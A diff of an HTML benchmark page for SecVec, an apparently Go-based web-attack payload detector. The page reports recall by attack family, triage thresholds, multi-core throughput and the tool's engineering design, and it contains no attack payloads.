+          <span class="summary-left"><span class="summary-caret">▸</span><span data-i18n="tbl1.sum">Table 3 · Full-Stack 8-Model Zero-Template-Overlap Holdout Evaluation Ledger (61 Classes, 287.7 KB Total)</span></span>
+          <span class="summary-badge">booktabs · 8 models · 0.00% FPR</span>
+        </summary>
+        <div class="table-disclosure-body">
+          <div class="booktabs-wrap">
+            <table class="booktabs">
+              <thead>
+                <tr>
+                  <th data-i18n="th.model">Model &amp; Subspace Tier</th>
+                  <th class="num-col" data-i18n="th.cls">Classes</th>
+                  <th class="num-col">Train / Eval</th>
+                  <th class="num-col">Acc</th>
+                  <th class="num-col">Macro-F1</th>
+                  <th class="num-col">Benign FPR</th>
+                  <th class="num-col">Hard-Neg FPR</th>
+                  <th class="num-col" data-i18n="th.size">Artifact</th>
+                </tr>
+              </thead>
+              <tbody id="tbl-models-body"></tbody>
+            </table>
+          </div>
+        </div>
+      </details>
+    </section>
+
+    <!-- §3 Unseen Wild Threat Recall, FNR Breakdown & 4-Tier Triage -->
+    <section class="paper-section" id="recall-triage">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s3.k">Section 3 · Threat Recall, False Negative Analysis &amp; Triage</div>
+        <h2 data-i18n="s3.h2">14-Family Unseen Attack Recall (92.69%), FNR Attribution &amp; 31.8K OOD Triage</h2>
+        <p class="section-lead" data-i18n="s3.p">
+          Tested on 1,709 unseen real-world exploit payloads harvested from OWASP CRS regression suites, Nuclei CVE templates, PayloadsAllTheThings, and SecLists (zero overlap with training generators), plus 200 long documents (5–48KB) with unfenced mid/tail injections and 31,822 external OOD streams.
+        </p>
+      </div>
+
+      <figure class="figure-card">
+        <div class="figure-toolbar">
+          <div class="figure-id"><span>Figure 3</span><span data-i18n="f3.title" style="color:inherit;margin:0">Per-Family Unseen Wild Threat Recall / FNR &amp; Four-Tier Non-Blocking Triage Funnel</span></div>
+          <div class="figure-controls" role="group" aria-label="Filter threat families">
+            <button class="fig-pill" data-fig3-filter="all" aria-pressed="true" data-i18n="flt.all14">All 14 Families</button>
+            <button class="fig-pill" data-fig3-filter="core" aria-pressed="false" data-i18n="flt.core">Core ≥90% (7)</button>
+            <button class="fig-pill" data-fig3-filter="tail" aria-pressed="false" data-i18n="flt.tail">Boundary Tail (7)</button>
+          </div>
+        </div>
+        <div class="figure-canvas" id="fig-recall"></div>
+        <div class="figure-legend">
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--teal)"></span><span data-i18n="leg.rec95">Recall ≥ 95% (JNDI, CRLF, LFI, SSTI, SSRF, XSS)</span></span>
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--cerulean)"></span><span data-i18n="leg.recMid">Recall 44.8–91.3% (Redirect, WebShell, NoSQLi, SQLi, XXE, CMDi, Deser, Prompt)</span></span>
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--ochre);opacity:0.45"></span><span data-i18n="leg.fnr">Single-Packet FNR Tail (7.31% overall · session-caught by EdgeGuard)</span></span>
+        </div>
+        <figcaption class="figure-caption" data-i18n="f3.cap">
+          <strong>Figure 3 | Unseen wild threat recall and operational triage calibration.</strong> <strong>a</strong>, Per-family detection recall vs single-packet false-negative rate across 1,709 unseen wild exploits (overall <strong>92.69%</strong> recall, <strong>7.31%</strong> FNR; hover any bar for CWE/ATT&amp;CK mapping and exact miss root causes). <strong>b</strong>, Calibrated 4-tier non-blocking triage funnel across 31,822 external OOD samples (<code>T4_Critical</code> achieves <strong>99.94%</strong> precision / 0.06% FDR; <code>T3+T4</code> eliminates 84.25% of external gray-zone false positives) alongside <strong>97.00%</strong> byte-span localization on 5–48KB documents.
+        </figcaption>
+      </figure>
+
+      <div class="callout-grid">
+        <div class="callout-box callout-crimson">
+          <div class="callout-title" data-i18n="fn1.t">Why Not Force-Overfit the Remaining 125 Missed Strings?</div>
+          <p data-i18n="fn1.p">Whitebox audit of all 125 single-packet misses in <code>wild_holdout</code> shows 34 bare dictionary words/JDK class names (<code>"like"</code>, <code>java.lang.Object</code>, <code>strip_tags()</code>), 18 pure narrative roleplay stories, 14 micro-probes (<code>&le;7B</code>), and 10 bare filenames without <code>../</code>. Forcing single-string alerts on bare words would shatter the <strong>&lt;0.5% benign FPR guarantee</strong>; in production, dictionary fuzzing bursts are caught within packets by <code>EdgeGuard</code> sliding windows and <code>256d WireHighFreqFuzzer</code>.</p>
+        </div>
+        <div class="callout-box">
+          <div class="callout-title" data-i18n="fn2.t">Eliminating the 1024B Head-Padding Blind Spot</div>
+          <p data-i18n="fn2.p">Attackers routinely prepend 8–32KB of benign JSON or prose to push SQLi/SSTI payloads past the 512-token / 1024-byte window of ONNX models. <code>AnalyzeDocumentTopN</code> scans 48KB payloads in single-pass L1d chunks with 256-bit <code>floodCharMask</code> tail protection, catching <strong>96.0%</strong> of hidden threats and localizing <strong>97.0% (194/200)</strong> to exact <code>[ByteStart, ByteEnd)</code> spans.</p>
         </div>
       </div>
 
-      <!-- Tab 4: 4-Tier Operational Triage -->
-      <div class="tab-panel" role="tabpanel" data-panel-group="fpfn" data-panel="triage-tiers" hidden>
-        <p class="panel-lead" data-i18n="fpfn.l4">在 <code>31,822</code> 条外部大规模 OOD 混合流量（<code>ROC-AUC = 0.8479</code>）与 <code>3,554</code> 条 <code>wild_holdout</code> 上校准的四级告警分诊表（直接调用 <code>pred.TriageTier()</code>）：</p>
-        <div class="cmp-wrap">
-          <table class="cmp-table">
-            <thead>
-              <tr>
-                <th>TriageTier()</th>
-                <th data-i18n="th.thresh">校准可信度门槛</th>
-                <th data-i18n="th.oodp">31.8K 外部 OOD 精确率 / FDR</th>
-                <th>wild_holdout Precision</th>
-                <th data-i18n="th.act">SOC 与网关联动策略建议</th>
-              </tr>
-            </thead>
-            <tbody>
-              <tr><td><span class="pill pill-ok">T4_Critical</span></td><td class="mono">&ge; 0.90</td><td class="col-hi">99.94% (FDR 0.06%)</td><td class="col-hi">100.00% (0 FP)</td><td data-i18n="tr.4">直通 P0 高优告警，或联动精确语法规则即时阻断</td></tr>
-              <tr><td><span class="pill pill-ok">T3_High</span></td><td class="mono">[0.80, 0.90)</td><td class="col-hi">97.06% (T3+T4 滤除 84.3% 误报)</td><td class="col-hi">99.72%</td><td data-i18n="tr.3">主力高可信分诊队列，计入 EdgeGuard 跨 CWE 累计隔离分</td></tr>
-              <tr><td><span class="pill pill-warn">T2_Review</span></td><td class="mono">[0.55, 0.80)</td><td class="mono">68.2% ~ 78.1%</td><td class="col-hi">98.20%</td><td data-i18n="tr.2">结合 HTTP 响应回显/500 错误二次确认（合法原生 SELECT 多在此档）</td></tr>
-              <tr><td><span class="pill">T1_LowNoise</span></td><td class="mono">&lt; 0.55</td><td class="mono">弱碰撞信号</td><td class="mono">—</td><td data-i18n="tr.1">默认折叠静音，仅采样 128B SQ8 向量供 ClusterAndTag2x 离线聚簇</td></tr>
-            </tbody>
-          </table>
+      <details class="table-disclosure" open>
+        <summary>
+          <span class="summary-left"><span class="summary-caret">▸</span><span data-i18n="tbl4.sum">Table 4 · Production Four-Tier Triage Calibration Guide (31,822 External OOD &amp; 3,554 wild_holdout)</span></span>
+          <span class="summary-badge">TriageTier() · 99.94% T4 precision</span>
+        </summary>
+        <div class="table-disclosure-body">
+          <div class="booktabs-wrap">
+            <table class="booktabs">
+              <thead>
+                <tr>
+                  <th>TriageTier()</th>
+                  <th class="num-col" data-i18n="th.gate">Credibility Gate</th>
+                  <th class="num-col">31.8K OOD Precision</th>
+                  <th class="num-col">OOD FDR</th>
+                  <th class="num-col">wild_holdout Prec</th>
+                  <th data-i18n="th.policy">Recommended Gateway &amp; SOC Action</th>
+                </tr>
+              </thead>
+              <tbody id="tbl-triage-body"></tbody>
+            </table>
+          </div>
         </div>
-      </div>
-    </div>
-  </div>
-</section>
+      </details>
 
-<!-- ============================= SECTION 2: SINGLE-CORE & MULTI-CORE SCALING ============================= -->
-<section class="section" id="scaling">
-  <div class="section-head">
-    <span class="section-eyebrow">SINGLE-CORE LATENCY &amp; MULTI-CORE LINEAR SCALING</span>
-    <h2 data-i18n="sc.h2">单核表现与多核并发扩展性（1 &rarr; 20 核实测）</h2>
-    <p data-i18n="sc.p">由于编译态自动机 <code>minirehs.Database</code> 与模型权重 <code>*secvec.Model</code> 100% 只读不可变，且每协程通过栈缓冲与 <code>sync.Pool</code> 实现 <code>0 B/op, 0 allocs/op</code> 零堆分配，多核并发完全无全局锁与 GC STW 停顿抖动。</p>
-  </div>
-
-  <div class="section-wrap">
-    <div class="cmp-wrap">
-      <table class="cmp-table">
-        <thead>
-          <tr>
-            <th data-i18n="sc.c1">并发核数 (Apple M1 Ultra · arm64)</th>
-            <th class="bar-cell" data-i18n="sc.c2">短载荷端到端 QPS (Embed2x + PredictFast2x)</th>
-            <th data-i18n="sc.c3">64KB 干净 .min.js 流式带宽</th>
-            <th data-i18n="sc.c4">64KB 高密攻击 Top-3 早退带宽</th>
-            <th data-i18n="sc.c5">64KB 对抗子链洪泛带宽</th>
-            <th data-i18n="sc.c6">加速比 &amp; 堆分配</th>
-          </tr>
-        </thead>
-        <tbody>
-          <tr>
-            <td class="mono"><strong>1 Core</strong> <span class="dim">(单核基线)</span></td>
-            <td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:7.1%"></div></div><span class="mono">95,850 QPS <span class="dim">(10.43 µs)</span></span></div></td>
-            <td class="mono">90.1 MB/s (<strong>0.72 Gbps</strong>)</td>
-            <td class="mono">177.5 MB/s (<strong>1.42 Gbps</strong>)</td>
-            <td class="mono">86.4 MB/s (<strong>0.69 Gbps</strong>)</td>
-            <td><span class="pill">1.00× · 0 allocs</span></td>
-          </tr>
-          <tr>
-            <td class="mono"><strong>2 Cores</strong></td>
-            <td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:14.0%"></div></div><span class="mono">188,537 QPS <span class="dim">(5.30 µs)</span></span></div></td>
-            <td class="mono">182.1 MB/s (<strong>1.46 Gbps</strong>)</td>
-            <td class="mono">344.1 MB/s (<strong>2.75 Gbps</strong>)</td>
-            <td class="mono">170.8 MB/s (<strong>1.37 Gbps</strong>)</td>
-            <td><span class="pill">1.97×~2.02× · 0 allocs</span></td>
-          </tr>
-          <tr>
-            <td class="mono"><strong>4 Cores</strong></td>
-            <td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:27.3%"></div></div><span class="mono">368,596 QPS <span class="dim">(2.71 µs)</span></span></div></td>
-            <td class="mono">357.7 MB/s (<strong>2.86 Gbps</strong>)</td>
-            <td class="mono">696.0 MB/s (<strong>5.57 Gbps</strong>)</td>
-            <td class="mono">337.2 MB/s (<strong>2.70 Gbps</strong>)</td>
-            <td><span class="pill">3.85×~3.97× · 0 allocs</span></td>
-          </tr>
-          <tr>
-            <td class="mono"><strong>8 Cores</strong></td>
-            <td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:53.8%"></div></div><span class="mono">727,802 QPS <span class="dim">(1.37 µs)</span></span></div></td>
-            <td class="mono">705.9 MB/s (<strong>5.65 Gbps</strong>)</td>
-            <td class="mono">1,359.7 MB/s (<strong>10.88 Gbps</strong>)</td>
-            <td class="mono">667.2 MB/s (<strong>5.34 Gbps</strong>)</td>
-            <td><span class="pill pill-ok">7.59×~7.84× · 0 allocs</span></td>
-          </tr>
-          <tr>
-            <td class="mono"><strong>16 Cores</strong> <span class="dim">(16P 全性能核)</span></td>
-            <td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:100%"></div></div><span class="col-hi">1,352,082 QPS <span class="dim">(739.6 ns)</span></span></div></td>
-            <td class="col-hi">1,345.4 MB/s (10.76 Gbps)</td>
-            <td class="col-hi">2,528.3 MB/s (20.23 Gbps)</td>
-            <td class="col-hi">1,288.6 MB/s (10.31 Gbps)</td>
-            <td><span class="pill pill-ok">14.11×~14.94× · 0 allocs</span></td>
-          </tr>
-          <tr>
-            <td class="mono"><strong>20 Cores</strong> <span class="dim">(16P + 4E)</span></td>
-            <td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:99.2%"></div></div><span class="col-hi">1,340,483 QPS <span class="dim">(746.0 ns)</span></span></div></td>
-            <td class="col-hi">1,399.6 MB/s (11.20 Gbps)</td>
-            <td class="col-hi">2,731.2 MB/s (21.85 Gbps)</td>
-            <td class="col-hi">1,379.5 MB/s (11.04 Gbps)</td>
-            <td><span class="pill pill-ok">最高 15.98× · 0 allocs</span></td>
-          </tr>
-        </tbody>
-      </table>
-    </div>
-
-    <p class="bench-note" data-i18n="sc.xeon" style="margin-top: 16px;">
-      <strong>双架构单核参考对照（ARM64 M1 Ultra vs x86_64 Intel Xeon @ 2.30GHz）：</strong>
-      纯 128d 27 类混合推理 <code>PredictFast2x</code> 在 M1 Ultra 单核为 <strong>4.59 µs（~21.8 万 QPS/core）</strong>、在 Xeon 2.3GHz 单核为 <strong>10.23 µs（~9.78 万 QPS/core）</strong>；端到端向量化+推理在 M1 Ultra 单核为 <strong>10.41 µs（~9.60 万 QPS/core）</strong>、在 Xeon 2.3GHz 单核为 <strong>22.60 µs（~4.42 万 QPS/core，2 vCPU 达 9.08 万 QPS）</strong>；<code>EdgeGuard</code> 已封禁 IP 短路单核无争用为 <strong>42.73 ns/op（~2,340 万 QPS/core）</strong>，20 核同时敲击同一热点 IP 分片时为 <strong>207.2 ns/op（单 IP ~483 万 QPS）</strong>，多源分布式僵尸网络跨 64 分片并发可达 <strong>1 亿+ QPS</strong>。
-    </p>
-  </div>
-</section>
-
-<!-- ============================= SECTION 3: WHY IS IT SO FAST? ============================= -->
-<section class="section section-alt" id="why-fast">
-  <div class="section-head">
-    <span class="section-eyebrow">SYSTEMS ENGINEERING UNDER THE HOOD</span>
-    <h2 data-i18n="why.h2">为什么无需 GPU / ONNX 也能达到单机 10–21 Gbps 与百万 QPS？</h2>
-    <p data-i18n="why.p">不是“用 Go 写了一堆 strings.Contains”，而是从 SIMD 寄存器预过滤、位并行自动机、L1d 缓存常驻、列主序稀疏线性代数到零分配栈内存的全栈协同设计：</p>
-  </div>
-
-  <div class="section-wrap">
-    <div class="cards">
-      <article class="card">
-        <div class="feature-head">
-          <span class="feature-num">01</span>
-          <h3 class="card-title" data-i18n="w1.t">C99 16-Bucket Fat Teddy SIMD + Glushkov 位并行</h3>
+      <details class="table-disclosure">
+        <summary>
+          <span class="summary-left"><span class="summary-caret">▸</span><span data-i18n="tbl3.sum">Table 5 · Per-Family Unseen Wild Attack Recall, FNR &amp; Whitebox Root-Cause Ledger (N = 1,709 + 200 Long-Doc)</span></span>
+          <span class="summary-badge">booktabs · 14 families · CWE + ATT&amp;CK</span>
+        </summary>
+        <div class="table-disclosure-body">
+          <div class="booktabs-wrap">
+            <table class="booktabs">
+              <thead>
+                <tr>
+                  <th data-i18n="th.fam">Threat Family</th>
+                  <th>CWE · ATT&amp;CK</th>
+                  <th class="num-col">Total</th>
+                  <th class="num-col">TP</th>
+                  <th class="num-col">FN</th>
+                  <th class="num-col">Recall</th>
+                  <th class="num-col">FNR</th>
+                  <th data-i18n="th.fnroot">Coverage &amp; Remaining FN Boundary</th>
+                </tr>
+              </thead>
+              <tbody id="tbl-recall-body"></tbody>
+            </table>
+          </div>
         </div>
-        <p class="card-desc" data-i18n="w1.d">启动期强制校验全部 460+ 叶子模式具备 <code>&ge;3B</code> 字面量（<code>NumAlwaysOn == 0</code>）。ARM NEON / x86 SSSE3 16 字节向量掩码直接过滤 99%+ 无关字节，候选命中通过 64 位寄存器位并行一次推进 64 个 NFA 状态与 Ragel CSR 规则链。</p>
-      </article>
+      </details>
+    </section>
 
-      <article class="card">
-        <div class="feature-head">
-          <span class="feature-num">02</span>
-          <h3 class="card-title" data-i18n="w2.t">双生无位置门控库 gateDB（防 36.9× 算力放大）</h3>
-        </div>
-        <p class="card-desc" data-i18n="w2.d">同源编译无位置报告的纯位掩码库 <code>gateDB (ReportLocation=false)</code>。面对 64KB 重复成千上万个半截子链的复杂度炸弹时，彻底消除 C 层 <code>cLocs</code> 动态扩容排序与二次重扫，吞吐从 29.9 Mbps 跃升至 11~21+ Gbps。</p>
-      </article>
-
-      <article class="card">
-        <div class="feature-head">
-          <span class="feature-num">03</span>
-          <h3 class="card-title" data-i18n="w3.t">单遍 32 KiB L1d 缓存流式分段 + Top-N 早退</h3>
-        </div>
-        <p class="card-desc" data-i18n="w3.d">零拷贝分段器 <code>SplitSegments</code> 以 ~3.5KB 块常驻单核 32 KiB L1d 数据缓存流式推进，结合 512B 微窗 256-bit 字符掩码去重；高置信非围栏攻击段满 <code>Top-N</code>（默认 3）即刻标记 <code>HighDensityBomb</code> 早退。</p>
-      </article>
-
-      <article class="card">
-        <div class="feature-head">
-          <span class="feature-num">04</span>
-          <h3 class="card-title" data-i18n="w4.t">256 字节 LUT 按需懒解码 &amp; 纯标量零 CGO 直通</h3>
-        </div>
-        <p class="card-desc" data-i18n="w4.d">单遍 ASCII 小写化同时通过 256B 位掩码查表检测转义触发位，95%+ 未编码 <code>.min.js</code>/JSON/散文完全跳过 3 遍解码器；纯数字与 UUID/Hex 摘要（占业务参数 40%+）走纯 Go 快速通道，0 次 CGO 调用。</p>
-      </article>
-
-      <article class="card">
-        <div class="feature-head">
-          <span class="feature-num">05</span>
-          <h3 class="card-title" data-i18n="w5.t">列主序转置稀疏矩阵乘（跳过 75%~85% 零列）</h3>
-        </div>
-        <p class="card-desc" data-i18n="w5.d">模型加载时将 MLP 首层权重 <code>w1T</code> 与多原型矩阵 <code>protoColT</code> 预转置为列主序，并预计算 16 种块掩码逆范数。由于白盒原语高度稀疏，推理时 <code>if xd == 0</code> 直接跳过 ~80% 零列，纯 27 类混合推理仅 4.59 µs。</p>
-      </article>
-
-      <article class="card">
-        <div class="feature-head">
-          <span class="feature-num">06</span>
-          <h3 class="card-title" data-i18n="w6.t">0 B/op 栈内存推理 &amp; 64 分片无伪共享并发</h3>
-        </div>
-        <p class="card-desc" data-i18n="w6.d"><code>PredictFast2x</code> 的归一化向量、192 维隐藏层与 256 原型点积全部位于固定栈数组（0 堆分配、0 GC 扫描）；<code>EdgeGuard</code> 采用 64 分片 × 4 路组相联定长表，兼顾 O(1) 隔离与防内存打爆。</p>
-      </article>
-    </div>
-  </div>
-</section>
-
-<!-- ============================= SECTION 4: TRAINABLE & EXTENSIBLE APIS ============================= -->
-<section class="section" id="trainable">
-  <div class="section-head">
-    <span class="section-eyebrow">TRAINABLE · INCREMENTAL · CLUSTERING · MATRYOSHKA UP/DOWNGRADE</span>
-    <h2 data-i18n="tr.h2">可训练与可扩展接口大全（纯 Go 闭环演进）</h2>
-    <p data-i18n="tr.p">无需依赖 PyTorch/scikit-learn 离线管线：直接用纯 Go 完成带难负例 Focal Loss 的从零训练、64d/128d/256d 套娃模型动态升降维、<code>&lt;1 ms</code> 在线 0-day 增量原型注入，以及未知流量无监督自动聚类转正。</p>
-  </div>
-
-  <div class="section-wrap">
-    <div class="tab-card" style="margin-bottom: 24px;">
-      <div class="tab-bar" role="tablist" data-tab-group="api">
-        <button class="tab-btn" role="tab" aria-selected="true" data-tab="api-fast" data-i18n="api.t1">A. 零分配分诊 + EdgeGuard</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="api-train" data-i18n="api.t2">B. 从零纯 Go 训练 + 套娃升降维</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="api-inc" data-i18n="api.t3">C. &lt;1ms 在线增量学习 + 热更新</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="api-cluster" data-i18n="api.t4">D. 无监督聚类打标 + 一键转正</button>
+    <!-- §4 Single-Core Latency & 1 -> 20 Core Linear Scaling -->
+    <section class="paper-section" id="scaling">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s4.k">Section 4 · Single-Core Latency &amp; Multi-Core Scaling</div>
+        <h2 data-i18n="s4.h2">10.4 µs Single-Core Inference &amp; 1 → 20 Core Lock-Free Scaling (1.35M QPS / 21.85 Gbps)</h2>
+        <p class="section-lead" data-i18n="s4.p">
+          Because compiled <code>minirehs.Database</code> automata and loaded <code>*secvec.Model</code> weights are 100% immutable read-only structures — and per-goroutine scratchpads execute on stack arrays with <strong>0 B/op, 0 allocs/op</strong> — concurrent throughput scales near-linearly across cores without GC stop-the-world jitter or cache-line false sharing.
+        </p>
       </div>
 
-      <div class="tab-panel" role="tabpanel" data-panel-group="api" data-panel="api-fast">
-        <div class="codeblock-wrap">
-          <button class="copy-btn" data-copy-target="#code-a">copy</button>
-<pre class="codeblock"><code id="code-a">pm, _ := secvec.DefaultPayloadModel()
-eg, _ := secvec.NewEdgeGuard(secvec.DefaultEdgeGuardConfig()) // 固定 4096 槽位 (~320KB)，防随机源 IP 打爆
+      <figure class="figure-card">
+        <div class="figure-toolbar">
+          <div class="figure-id"><span>Figure 4</span><span data-i18n="f4.title" style="color:inherit;margin:0">1 → 20 Core Throughput Scaling (Apple M1 Ultra) &amp; Cross-Architecture Single-Core Latency</span></div>
+          <div class="figure-controls" role="group" aria-label="Toggle scaling metric">
+            <button class="fig-pill" data-fig4-mode="qps" aria-pressed="true" data-i18n="flt.qps">Short Payload QPS (0 alloc)</button>
+            <button class="fig-pill" data-fig4-mode="gbps" aria-pressed="false" data-i18n="flt.gbps">64KB Stream Bandwidth (Gbps)</button>
+          </div>
+        </div>
+        <div class="figure-canvas" id="fig-scaling"></div>
+        <div class="figure-legend">
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--crimson)"></span><span data-i18n="leg.scCrimson">End-to-End QPS (1.35M) / 64KB Dense Bomb Top-3 (21.85 Gbps)</span></span>
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--teal)"></span><span data-i18n="leg.scTeal">Zero-Alloc Operations (0 B/op) &amp; Clean 64KB .min.js (11.20 Gbps)</span></span>
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--cerulean)"></span><span data-i18n="leg.scBlue">Rich-Explain / Full HTTP Flow / Subchain Flood (11.04 Gbps)</span></span>
+        </div>
+        <figcaption class="figure-caption" data-i18n="f4.cap">
+          <strong>Figure 4 | Multi-core linear scaling and single-core latency profile.</strong> <strong>a</strong>, Measured on Apple M1 Ultra (16 performance + 4 efficiency cores, <code>CGO_ENABLED=1</code>, <code>-cpu=1,2,4,8,16,20</code>): end-to-end 128d embedding + 27-class inference scales <strong>14.11×</strong> across 16P cores to <strong>1,352,082 QPS</strong> (739.6 ns amortized, 0 allocs), while 64KB streaming reaches <strong>11.20 Gbps</strong> on clean <code>.min.js</code> (15.54×) and <strong>21.85 Gbps</strong> on high-density bombs (15.39×). <strong>b</strong>, Log-scale single-core latency ladder spanning <strong>42.73 ns</strong> (<code>EdgeGuard</code> cutoff) to <strong>727.6 µs</strong> (full 64KB scan), with Xeon 2.30GHz x86_64 comparisons in hover tooltips.
+        </figcaption>
+      </figure>
 
-// 1. 边缘防 DDoS 守卫：已封禁 IP 直接 ~42.7 ns/op 零分配短路！首次命中 64KB 炸弹或多 CWE 阈值触发上报
-dec := eg.InspectPayload(clientIP, rawPayload)
-if dec.FastShortCircuit {
-    return
+      <details class="table-disclosure" open>
+        <summary>
+          <span class="summary-left"><span class="summary-caret">▸</span><span data-i18n="tbl5.sum">Table 6 · Multi-Core Scaling Matrix Across 1 → 2 → 4 → 8 → 16 → 20 Cores (Apple M1 Ultra, 0 GC Jitter)</span></span>
+          <span class="summary-badge">1.35M QPS · 21.85 Gbps · up to 15.98×</span>
+        </summary>
+        <div class="table-disclosure-body">
+          <div class="booktabs-wrap">
+            <table class="booktabs">
+              <thead>
+                <tr>
+                  <th>GOMAXPROCS</th>
+                  <th class="num-col">Short512 Embed+Predict</th>
+                  <th class="num-col">64KB Clean .min.js</th>
+                  <th class="num-col">64KB Dense Bomb Top-3</th>
+                  <th class="num-col">64KB Subchain Flood</th>
+                  <th class="num-col" data-i18n="th.spd">Speedup</th>
+                </tr>
+              </thead>
+              <tbody id="tbl-scaling-body"></tbody>
+            </table>
+          </div>
+        </div>
+      </details>
+
+      <details class="table-disclosure">
+        <summary>
+          <span class="summary-left"><span class="summary-caret">▸</span><span data-i18n="tbl6.sum">Table 7 · Cross-Architecture Single-Core Latency &amp; Memory Allocation Ledger (Apple M1 Ultra vs Intel Xeon 2.3GHz)</span></span>
+          <span class="summary-badge">arm64 vs amd64 · benchmem</span>
+        </summary>
+        <div class="table-disclosure-body">
+          <div class="booktabs-wrap">
+            <table class="booktabs">
+              <thead>
+                <tr>
+                  <th data-i18n="th.bench">Benchmark Operation</th>
+                  <th class="num-col">M1 Ultra (1c)</th>
+                  <th class="num-col">M1 Throughput</th>
+                  <th class="num-col">Xeon 2.3G (1c)</th>
+                  <th class="num-col">Xeon Throughput</th>
+                  <th class="num-col">Heap Allocs</th>
+                </tr>
+              </thead>
+              <tbody id="tbl-singlecore-body"></tbody>
+            </table>
+          </div>
+        </div>
+      </details>
+    </section>
+
+    <!-- §5 Why Performance Is So High & EdgeGuard Anti-DDoS -->
+    <section class="paper-section" id="why-fast">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s5.k">Section 5 · Systems Engineering &amp; Anti-DDoS Resilience</div>
+        <h2 data-i18n="s5.h2">Why SecVec Is So Fast: Six Hardware-Sympathetic Pillars &amp; EdgeGuard Quarantine</h2>
+        <p class="section-lead" data-i18n="s5.p">
+          SecVec is not a regex loop wrapped in Go. Its sub-10µs latency and immunity to algorithmic complexity bombs stem from six co-designed optimizations across SIMD prefiltering, locationless bit-parallel automata, L1d cache residency, sparse transposed linear algebra, and fixed-RAM sharded quarantine.
+        </p>
+      </div>
+
+      <figure class="figure-card">
+        <div class="figure-toolbar">
+          <div class="figure-id"><span>Figure 5</span><span data-i18n="f5.title" style="color:inherit;margin:0">Algorithmic Ablation (Twin gateDB &amp; Sparse MatMul) and EdgeGuard Bomb Quarantine Lifecycle</span></div>
+        </div>
+        <div class="figure-canvas" id="fig-pillars"></div>
+        <figcaption class="figure-caption" data-i18n="f5.cap">
+          <strong>Figure 5 | Algorithmic complexity defense and EdgeGuard quarantine mechanics.</strong> <strong>a</strong>, Co-compiling a locationless bit-parallel <code>gateDB</code> eliminates C-layer <code>cLocs</code> sorting/reallocation explosions under adversarial 64KB subchain floods (<strong>36.9×</strong> per-core speedup), <code>Top-3</code> saturation halves 64KB bomb scan cost (<strong>2.02×</strong>), and column-major transposed weights (<code>w1T</code>/<code>protoColT</code>) skip 75–85% zero-valued features. <strong>b</strong>, Upon detecting a 64KB <code>HighDensityBomb</code> or cross-CWE threshold breach, <code>EdgeGuard</code> quarantines the source IP inside a fixed ~320 KB set-associative table (64 shards × 64 buckets × 4 ways), dropping subsequent packet cost to <strong>42.73 ns/op</strong> (1c) / <strong>207.2 ns/op</strong> (20c hammering the same hot IP) / <strong>&gt;100M QPS</strong> across distributed botnets.
+        </figcaption>
+      </figure>
+
+      <div class="spec-grid">
+        <article class="spec-card">
+          <div class="spec-num">PILLAR 01 · SIMD + MVS</div>
+          <h3 data-i18n="p1.t">16-Bucket Fat Teddy (NumAlwaysOn=0)</h3>
+          <p data-i18n="p1.d">Boot-time invariant enforces <code>&ge;3B</code> literal anchors across all 460+ patterns. NEON <code>vqtbl1q_u8</code> / SSSE3 <code>pshufb</code> skips 99%+ clean bytes at L1 bandwidth before advancing 64 NFA states per word in Glushkov MVS.</p>
+        </article>
+        <article class="spec-card">
+          <div class="spec-num">PILLAR 02 · TWIN GATEDB</div>
+          <h3 data-i18n="p2.t">36.9× Subchain-Flood Immunity</h3>
+          <p data-i18n="p2.d">Pairs location-reporting <code>prog</code> with a locationless bitmask <code>gateDB</code> (<code>WithReportLocation(false)</code>), preventing <code>cLocs</code> heap explosions when attackers repeat thousands of partial exploit tokens.</p>
+        </article>
+        <article class="spec-card">
+          <div class="spec-num">PILLAR 03 · L1D STREAMING</div>
+          <h3 data-i18n="p3.t">32 KiB Chunks &amp; Top-N Bailout</h3>
+          <p data-i18n="p3.d">Zero-copy <code>SplitSegments</code> streams ~3.5KB L1d-resident windows with 256-bit <code>floodCharMask</code> dedup + forced tail inspection, exiting early once <code>Top-N</code> unfenced exploit spans saturate.</p>
+        </article>
+        <article class="spec-card">
+          <div class="spec-num">PILLAR 04 · LAZY LUT &amp; SCALARS</div>
+          <h3 data-i18n="p4.t">256B LUT &amp; 0-CGO Scalar Gate</h3>
+          <p data-i18n="p4.d">Single-pass <code>asciiLowerAndInspect</code> skips multi-pass decoding on 95%+ unencoded JSON/code/prose, while clean integers and UUID/Hex digests bypass CGO completely in ~1.84 µs.</p>
+        </article>
+        <article class="spec-card">
+          <div class="spec-num">PILLAR 05 · SPARSE MATMUL</div>
+          <h3 data-i18n="p5.t">Column-Major w1T &amp; protoColT</h3>
+          <p data-i18n="p5.d">Pre-transposed column-major MLP &amp; prototype matrices skip <code>xd == 0</code> columns (75–85% sparsity) and stream non-zero FMA ops at stride-1 with precomputed 16-mask inverse norms (4.59 µs).</p>
+        </article>
+        <article class="spec-card">
+          <div class="spec-num">PILLAR 06 · ZERO ALLOC</div>
+          <h3 data-i18n="p6.t">0 B/op Stack &amp; Lock-Free Models</h3>
+          <p data-i18n="p6.d"><code>sync.Pool</code> workspaces + stack-allocated hidden/prototype buffers (<code>[192]float32</code>, <code>[256]float32</code>) yield 0 heap allocations and 14.11–15.98× multi-core scaling with zero mutexes.</p>
+        </article>
+      </div>
+    </section>
+
+    <!-- §6 Honest Boundaries & Non-Blocking Deployment Doctrine -->
+    <section class="paper-section" id="boundaries">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s6.k">Section 6 · Deployment Doctrine &amp; Threats to Validity</div>
